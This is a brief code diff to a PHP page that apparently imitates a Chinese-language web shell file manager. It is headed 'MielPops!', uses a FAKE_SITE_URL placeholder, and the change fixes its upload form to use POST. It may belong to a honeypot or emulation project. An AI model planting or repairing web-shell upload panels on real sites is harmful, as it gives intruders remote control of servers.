@@ -60,7 +60,7 @@ MielPops!
  <table width=85% border=0 bgcolor=#555555 align=center>
 </table><table width=100% border=0 bgcolor=#555555><tbody><tr><td><form method=GET>地址:
 <input type=text size=80 name=path value=/sites/<?php echo FAKE_SITE_URL; ?>/www/> <input type=submit value=转到></form>
-<br><form method=GET enctype=multipart/form-data action=&quot;<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?eanver=editr&amp;amp;p=%2Fsites%2F<?php echo FAKE_SITE_URL; ?>%2Fwww%2F&quot;>
+<br><form method=POST enctype=multipart/form-data action=<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?eanver=editr&amp;amp;p=%2Fsites%2F<?php echo FAKE_SITE_URL; ?>%2Fwww%2F&quot;>
 <input type=button value=新建文件> <input type=button value=新建目录>
 &amp;nbsp;&amp;nbsp;&amp;nbsp;&amp;nbsp;&amp;nbsp; <input type=file name=upfilet value size>
  <input type=submit name=uploadt value=上传 size>
